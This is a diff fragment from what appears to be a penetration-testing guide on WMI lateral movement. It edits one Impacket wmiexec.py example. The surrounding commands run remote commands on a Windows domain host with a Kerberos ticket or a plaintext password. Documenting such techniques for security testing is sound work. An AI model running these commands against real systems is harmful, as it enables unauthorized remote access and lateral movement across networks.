@@ -57,7 +57,7 @@ WMI (Windows Management Instrumentation) is a legitimate Windows administration 
 
    # With Kerberos ticket
    export KRB5CCNAME=admin.ccache
-   wmiexec.py -k -no-pass domain.local/<EMAIL-REDACTED>
+   wmiexec.py -k -no-pass domain.local/admin@TARGET01.domain.local
 
    # Execute specific command (non-interactive)
    wmiexec.py domain.local/admin:'Password123'@10.10.10.50 "ipconfig /all"
